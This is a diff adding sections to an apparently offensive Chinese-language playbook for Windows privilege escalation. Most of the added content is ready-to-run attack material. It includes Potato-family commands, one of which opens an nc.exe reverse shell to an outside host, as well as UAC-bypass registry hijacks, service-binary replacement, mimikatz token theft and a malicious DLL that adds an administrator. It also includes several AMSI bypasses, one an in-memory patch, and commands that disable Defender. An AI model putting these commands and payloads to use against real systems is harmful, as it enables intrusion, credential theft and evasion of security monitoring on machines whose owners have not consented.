@@ -139,6 +139,186 @@ python3 CVE-2021-1675.py <DOMAIN>/<USER>:<PASS>@<TARGET> '\\<VPS>\share\p.dll'  
 | CVE-2023-28252 CLFS | Win10/11/Server 2022 | 提权稳定度较高，需驱动可加载 |
 | CVE-2024-21338 appid.sys | Win10/11 | 需已知偏移，适合练手不适合赶时间 |
 
+### 补充：1. 快速侦察（自动化脚本，先跑一遍再手查）
+
+```powershell
+# 当前权限与补丁面（与 §3.1 同一批，脚本只是省手敲）
+whoami /priv; systeminfo
+# WinPEAS（覆盖面最广，输出长，先落文件再筛）
+.\winPEAS.exe > C:\Windows\Temp\peas.txt 2>&1; Select-String -Path C:\Windows\Temp\peas.txt -Pattern 'SeImpersonate|Unquoted|AlwaysInstall|Modifiable'
+# PowerUp（PowerSploit）
+. .\PowerUp.ps1; Invoke-AllChecks
+# PrivescCheck（比 PowerUp 细，含服务 ACL 与注册表权限）
+. .\PrivescCheck.ps1; Invoke-PrivescCheck -Extended
+```
+
+### 补充：2. Potato 家族细分（按 OS 版本 + 补丁选型，别一把梭）
+
+适用前提：`whoami /priv` 有 `SeImpersonatePrivilege` 或 `SeAssignPrimaryTokenPrivilege`（IIS / MSSQL / WebShell 最常见）。
+
+| 工具 | 适用版本 | 命令 | 备注 |
+|---|---|---|---|
+| PrintSpoofer | Win10 / Server 2019+ | `.\PrintSpoofer.exe -i -c cmd` / `-c "powershell -ep bypass"` / `-c "cmd /c \\<COLLAB>\share\nc.exe -e cmd <VPS> 4444"` | 依赖 Spooler 在跑；Server 2022 该原语已修 |
+| GodPotato | Win8 – Server 2022 通吃 | `.\GodPotato.exe -cmd "cmd /c whoami"`；`-cmd "cmd /c net user <USER> <PASS> /add && net localgroup administrators <USER> /add"`；`-cmd "powershell -ep bypass -enc <BASE64>"` | 走 DCOM IStorage，不依赖 Spooler，优先 |
+| JuicyPotato | Win7 / 2008R2 / 2016 及以下 | `.\JuicyPotato.exe -l 1337 -p C:\Windows\System32\cmd.exe -a "/c net user <USER> <PASS> /add" -t * -c {CLSID}` | 必须给该 build 可用的 CLSID（如 Win10 `{F7FD3FD6-9994-452D-8DA7-9A8FD87AEEF4}`）；2019+ 无可用 CLSID |
+| RoguePotato | 需攻击机 135 转发 | 攻击机 `socat tcp-listen:135,reuseaddr,fork tcp:<TARGET>:9999`；目标 `.\RoguePotato.exe -r <VPS> -e "cmd /c whoami > C:\Temp\whoami.txt" -l 9999` | 仅当 135 可回连时用，噪声大 |
+
+判据统一：新起进程的 `whoami` = `nt authority\system`（在当前 shell 里打印出来的字不算）。
+
+### 补充：3. UAC 绕过（管理员组但不是 High IL）
+
+```powershell
+# ① fodhelper（Win10，无需文件落地）
+New-Item -Path "HKCU:\Software\Classes\ms-settings\shell\open\command" -Force
+New-ItemProperty -Path "HKCU:\Software\Classes\ms-settings\shell\open\command" -Name "DelegateExecute" -Value "" -Force
+Set-ItemProperty -Path "HKCU:\Software\Classes\ms-settings\shell\open\command" -Name "(Default)" -Value "cmd /c start cmd.exe" -Force
+Start-Process "C:\Windows\System32\fodhelper.exe"
+Remove-Item "HKCU:\Software\Classes\ms-settings\" -Recurse -Force          # 清理
+
+# ② eventvwr（mscfile 劫持，Win7–Win10 早期版本有效）
+$regPath = "HKCU:\Software\Classes\mscfile\shell\open\command"
+New-Item -Path $regPath -Force
+Set-ItemProperty -Path $regPath -Name "(Default)" -Value "cmd.exe /c whoami > C:\Temp\out.txt"
+Start-Process "eventvwr.exe"; Start-Sleep -s 3
+Remove-Item "HKCU:\Software\Classes\mscfile\" -Recurse -Force
+
+# ③ UACME（60+ 种方法，编号按 build 选）
+akagi64.exe 61 C:\Temp\payload.exe
+```
+
+判据：新窗口 `whoami /groups | findstr 16384` 回 `High Mandatory Level`（只是免 UAC，不是 SYSTEM）。`AppInfo` 服务被停时以上全废。
+
+### 补充：4. 服务配置错误（PowerUp 一键 + 服务 EXE 替换）
+
+```powershell
+# 找可写的自启服务二进制
+Get-WmiObject Win32_Service | Where-Object {$_.StartMode -eq 'Auto'} | Select-Object Name, PathName
+Invoke-ServiceAbuse -Name 'VulnerableService'          # PowerUp：自动生成 binpath 复写命令
+
+# 手工：直接替换服务 EXE（先备份原 exe，见 §六）
+copy /y C:\Temp\nc.exe "C:\Program Files\Vulnerable\service.exe"
+sc stop VulnerableService; sc start VulnerableService
+
+# 或改服务执行路径
+sc config VulnerableService binpath= "cmd /c net user <USER> <PASS> /add"
+sc stop VulnerableService && sc start VulnerableService
+```
+
+### 补充：5. Token 窃取（mimikatz / Incognito）
+
+```powershell
+.\mimikatz.exe "privilege::debug" "token::elevate" "token::list" "exit"     # 列可用 token
+.\mimikatz.exe "privilege::debug" "token::elevate" "exit"                   # 窃取 SYSTEM token，当前进程转 SYSTEM
+# Metasploit 路线（已有 meterpreter 时）
+# meterpreter > load incognito
+# meterpreter > list_tokens -u
+# meterpreter > impersonate_token "NT AUTHORITY\\SYSTEM"
+```
+
+### 补充：6. DLL 劫持（ProcMon 定位 + 载荷生成）
+
+```powershell
+# ① 定位：Process Monitor 过滤 Result 含 NAME NOT FOUND 且 Path 以 .dll 结尾
+# ② 确认该目录对当前身份可写：icacls "<DIR>"
+# ③ 生成同名恶意 DLL 放到可写的高优先级搜索路径
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=<VPS> LPORT=4444 -f dll > evil.dll
+```
+
+最小 C 版 DLL（不依赖 msfvenom，编译体积小、特征少）：
+
+```c
+#include <windows.h>
+#include <stdlib.h>
+BOOL WINAPI DllMain(HINSTANCE h, DWORD r, LPVOID p) {
+    if (r == DLL_PROCESS_ATTACH) system("cmd /c net user <USER> <PASS> /add & net localgroup administrators <USER> /add");
+    return TRUE;
+}
+```
+
+判据：触发该 DLL 加载的进程以 SYSTEM 起后再看 `net localgroup administrators`；只"放进去"不算。
+
+### 补充：8. Bypass AMSI（执行 PowerShell 攻击脚本前必做）
+
+```powershell
+# 方法一：一键关掉（最简，特征明显）
+[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
+# 若被签名拦，拆字符串再打
+$a=[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')
+$b=$a.GetField('amsiInitFailed','NonPublic,Static')
+$b.SetValue($null,$true)
+
+# 方法二：降级到 v2（v2 不支持 AMSI）
+powershell.exe -version 2
+$PSVersionTable.PSVersion
+
+# 方法三：内存补丁 AmsiOpenSession（最稳）
+$p = @"
+using System; using System.Runtime.InteropServices;
+public class AMSIBypass {
+  [DllImport("kernel32")] public static extern IntPtr GetProcAddress(IntPtr h, string n);
+  [DllImport("kernel32")] public static extern IntPtr LoadLibrary(string n);
+  [DllImport("kernel32")] public static extern bool VirtualProtect(IntPtr a, UIntPtr s, uint f, out uint o);
+  public static void Patch() {
+    string lib = new string(new char[]{'a','m','s','i','.','d','l','l'});
+    IntPtr h = LoadLibrary(lib); IntPtr a = GetProcAddress(h, "AmsiOpenSession");
+    uint old = 0; VirtualProtect(a, (UIntPtr)6, 0x40, out old);
+    byte[] patch = { 0xB8, 0xFF, 0xFF, 0xFF, 0xFF, 0xC3 };   // mov eax,-1; ret
+    Marshal.Copy(patch, 0, a, patch.Length); VirtualProtect(a, (UIntPtr)6, old, out old);
+  }
+}
+"@
+Add-Type $p; [AMSIBypass]::Patch()
+```
+
+验证：敲 `'amsicontext'`，无报错 = 已绕过。选择口径：交互式快绕过用方法一；存在 PS v2 用方法二；要稳定、脚本化用方法三；已是管理员可 `Set-MpPreference -DisableRealtimeMonitoring $true`（同时关掉 Defender 实时面，噪声最大）。
+
+### 补充：服务型 / 工具型软件提权（研究 PoC，落地前核版本）
+
+拿到低权 shell 后先枚举远控 / 系统工具类软件——它们普遍是 **SYSTEM 服务 + 命名管道 + COM `IMPERSONATE`**：
+
+| 目标软件 | 攻击面 | 要点 |
+|---|---|---|
+| AnyDesk | 打印机 COM 冒充 → SYSTEM | SYSTEM 服务接口缺调用者校验 → COM 冒充提权 |
+| System Informer | 可信主机服务（phsvc）LPE | "受信任"≠"是自己人"：服务/驱动接口未校验调用者身份的通用形态 |
+
+类级规律（比具体 PoC 更耐用）：SYSTEM 服务调用你传进来的对象/路径/句柄时先问三句——**调用者身份验了吗？该来源绝对可信吗？能不能换成我控的？** 提权后同族转 `windows-persistence`。
+
+### 补充：快速决策树
+
+```text
+whoami /priv
+ ├─ SeImpersonatePrivilege      → GodPotato（首选）/ PrintSpoofer / JuicyPotato（按 build）
+ ├─ SeDebugPrivilege            → mimikatz token::elevate（或 comsvcs MiniDump 打 lsass）
+ ├─ SeBackupPrivilege           → reg save SAM/SYSTEM、robocopy /b 取 NTDS.dit
+ ├─ SeRestorePrivilege / SeTakeOwnership → 任意路径写 + takeown/icacls
+ └─ 无可用特权 →
+     ├─ 在管理员组（High 未提）→ UAC 绕过（fodhelper / eventvwr / UACME）
+     ├─ AlwaysInstallElevated 两处=1 → 恶意 MSI
+     ├─ 服务弱权限 / 未加引号路径   → PowerUp Invoke-AllChecks + §3.3
+     ├─ DLL 搜索顺序可写          → ProcMon 定位 + 同名 DLL
+     └─ 补丁缺失                 → 内核 CVE（先核 KB，再算崩机代价）
+```
+
+### 补充：7. 常见 Windows 内核 / 组件 CVE 清单（旧版追加表）
+
+| CVE | 影响版本 | 类型与要点 |
+|---|---|---|
+| CVE-2021-1675 / CVE-2021-34527 | Win7–Server 2019（Spooler 在跑） | PrintNightmare，本地 SYSTEM 或远程 RCE（远程版 `python3 CVE-2021-1675.py <DOM>/<USER>:<PASS>@<TARGET> '\\<VPS>\share\p.dll'`） |
+| CVE-2019-1388 | Win7 / Server 2008 | UAC 对话框提权：证书链查看器以高权起进程 → `cmd` 落到 High |
+| CVE-2020-0787 | Win7 – Win10 1903 | BITS 服务符号链接/文件操作提权，PoC 稳定但需可写目录 |
+| CVE-2016-0099 | Win7 – Server 2012 R2 | 二次登录服务（Secondary Logon）提权 |
+| CVE-2021-36934 | Win10 1809–21H1 | HiveNightmare：`BUILTIN\Users:(I)(RX)` 时直读 SAM/SYSTEM/SECURITY |
+| CVE-2021-1732 | Win10 20H2 / Server 2019 | win32k 提权，build 必须匹配，PoC 有崩机率 |
+| CVE-2023-28252 | Win10/11 / Server 2022 | CLFS 提权，稳定度较高，需驱动可加载 |
+| CVE-2024-21338 | Win10/11 | appid.sys，需已知偏移，练手向 |
+
+```bash
+# 本库检测脚本（远程核补丁面）
+python3 tools/ops/windows_lpe_checker.py --target <IP> --user <USER> --pass <PASS>
+```
+
+内核 CVE 一律最后打：先 `wmic qfe list brief` / `Get-HotFix` 核 KB，再评估崩机代价（见 §五.10）。
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
@@ -160,6 +340,10 @@ python3 CVE-2021-1675.py <DOMAIN>/<USER>:<PASS>@<TARGET> '\\<VPS>\share\p.dll'  
 5. **`icacls` 的 `(F)` 属于 `BUILTIN\Users` 仍写不进**：显式 `(DENY)` 优先、卷只读、或 AppLocker 拦。必须实测 `echo x > "<dir>\t.txt"` 才算可写。
 6. **PrintSpoofer 失败就当 SeImpersonate 没用**：它依赖 Spooler，Server 2022 已修该原语。换 GodPotato（走 DCOM IStorage 触发），家族要按 build 选，一次失败不等于整条路死了。
 7. **`msiexec /quiet` 没报错就以为装了 payload**：`/quiet` 吞错误，x86 MSI 在 x64 上、或 payload 被 Defender 拦，都会静默失败。去 `C:\Windows\Temp` 找落地文件、或在 `<VPS>` 看监听有没有回连。
+8. **AMSI 拦了脚本就判"PowerShell 面打不了"**：先 `'amsicontext'` 自测有没有真被拦；被拦就上拆分字符串 / v2 降级 / 内存补丁（§三 补充 8），脚本面通常能救回来。
+9. **`%System32%\wbem` 这类路径在 32 位 shell 里落错目录**：WOW64 会把 `System32` 重定向到 `SysWOW64`，DLL 看着"落下去了"但高权进程读的是另一个目录。用 `Sysnative` 或直接写全路径复核。
+10. **内核 CVE 只看 `systeminfo` 版本不看补丁**：Build 落在区间但 KB 已打，执行 PoC 的代价是蓝屏。先 `wmic qfe` / `Get-HotFix` 核 KB，再决定是否上。
+11. **服务型软件 PoC 版本不符就判"没有这条面"**：AnyDesk / System Informer 这类是版本敏感的，版本不对 PoC 必失败；按「调用者身份有没有验」这条类级规律换目标软件继续找，别用一次失败否掉整类。
 
 ## 六、清理与留痕
 
@@ -171,6 +355,6 @@ python3 CVE-2021-1675.py <DOMAIN>/<USER>:<PASS>@<TARGET> '\\<VPS>\share\p.dll'  
 - 留痕：每步一行 `时间 | 命中项 | 命令原文 | 回显首行 | 还原命令` 写 `runs/lpe-windows.md`；截图 `whoami`+`whoami /priv`+`reg save` 成功三张。
 - 别人的马：目标上常见冰蝎/哥斯拉马与别队落地的 `C:\Windows\Temp\*.exe`，标注"非我方"后不删。
 
-## 七、与相邻卡的分工
+## 七、与相邻卡分工
 
 本卡只负责**把当前这台 Windows 的身份提到 SYSTEM/管理员**，并留下可复现路径。驻留交 `windows-persistence`，凭据收割交 `host-credential-harvest`，进内网交 `tunnel-c2`，域内升权交 `ad-domain-dominance`，数据库面提权交 `db-privesc`；Linux 主机走 `linux-lpe`，两卡不互抄命令。
